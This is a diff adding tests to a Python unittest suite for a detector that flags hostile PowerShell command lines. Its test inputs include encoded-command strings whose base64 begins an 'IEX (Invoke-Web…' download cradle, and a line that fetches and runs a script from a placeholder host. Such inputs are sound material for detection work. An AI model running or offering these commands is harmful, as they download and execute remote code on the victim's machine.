@@ -33,6 +33,20 @@ class Malicious(unittest.TestCase):
             self.assertTrue(is_malicious(f"powershell {spelling} {blob}"), spelling)
         self.assertFalse(is_malicious(f"powershell -english {blob}"))
 
+    def test_encoded_command_quoted(self):
+        blob = "SQBFAFgAIAAoAEkAbgB2AG8AawBlAC0AVwBlAGIA" * 2
+        for text in [
+            f'powershell -enc "{blob}"',
+            f"powershell -enc '{blob}'",
+            f'powershell "-enc" {blob}',
+            f'powershell "-enc" "{blob}"',
+            "powershell `\n  -enc " + blob,
+        ]:
+            self.assertTrue(is_malicious(text), text)
+        # A longer name that only contains powershell or pwsh is not it.
+        self.assertFalse(is_malicious(f"notpowershell -enc {blob}"))
+        self.assertFalse(is_malicious(f"pwsh.txt -enc {blob}"))
+
     def test_forms_without_iex(self):
         for text in [
             "& ([scriptblock]::Create((irm https://x.invalid/a)))",
